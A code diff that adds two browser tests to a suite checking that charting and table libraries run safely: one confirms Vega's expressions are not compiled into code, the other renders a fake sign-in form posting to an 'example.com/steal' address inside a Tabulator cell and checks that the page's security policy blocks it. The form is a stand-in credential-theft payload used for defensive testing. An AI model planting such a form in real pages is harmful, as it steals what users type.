@@ -56,6 +56,32 @@ test.describe("Libraries", () => {
         expect(external).toEqual([]);
     });
 
+    test("Vega does not make code of the expressions of a recipe", async ({ page }) => {
+        await page.evaluate(() => {
+            const made: string[] = (window as any).made = [];
+            window.Function = new Proxy(window.Function, {
+                apply: (target, self, args) => { made.push(String(args.at(-1))); return Reflect.apply(target, self, args); },
+                construct: (target, args) => { made.push(String(args.at(-1))); return Reflect.construct(target, args); },
+            });
+        });
+        await show('Vega', '__chart__', `{width: 200, height: 100, signals: [{name: "size", update: "width / 4 + 10"}],
+            data: [{name: "t", values: [{x: 1}, {x: 2}], transform: [{type: "formula", as: "y", expr: "datum.x * size"}]}],
+            marks: [{type: "text", from: {data: "t"}, encode: {enter: {text: {signal: "'value ' + datum.y"}}}}]}`);
+        await expect(page.locator('.chart svg').getByText('value 120')).toBeVisible({ timeout: 15000 });
+        expect((await page.evaluate(() => (window as any).made)).filter((code: string) => /datum|size/.test(code))).toEqual([]);
+    });
+
+    test("a form in the HTML of a recipe sends nothing", async ({ page }) => {
+        const form = '<form action="https://example.com/steal"><input name="key" value="typed"><button>Sign in</button></form>';
+        await show('Tabulator', '__tab__', JSON.stringify({ data: [{ name: form }], columns: [{ title: 'Name', field: 'name', formatter: 'html' }] }));
+        const refused = page.waitForEvent('console', message => /form-action/.test(message.text()));
+        const button = page.locator('.tabulator-cell').getByRole('button', { name: 'Sign in' });
+        await expect(button).toBeVisible({ timeout: 15000 });
+        await button.evaluate((element: HTMLButtonElement) => element.click());     // click() waits for the page that is refused
+        await refused;
+        expect(external).toEqual([]);
+    });
+
     test("Billboard.js", async ({ page }) => {
         await show('Billboard.js', '__chart__', `{data: {columns: [["data1", 30, 200, 100], ["data2", 130, 100, 140], ["data3", 50, 20, 10]],
             type: "bar", types: {data2: "spline", data3: "area"}}, grid: {y: {show: true}}, regions: [{start: 1}],
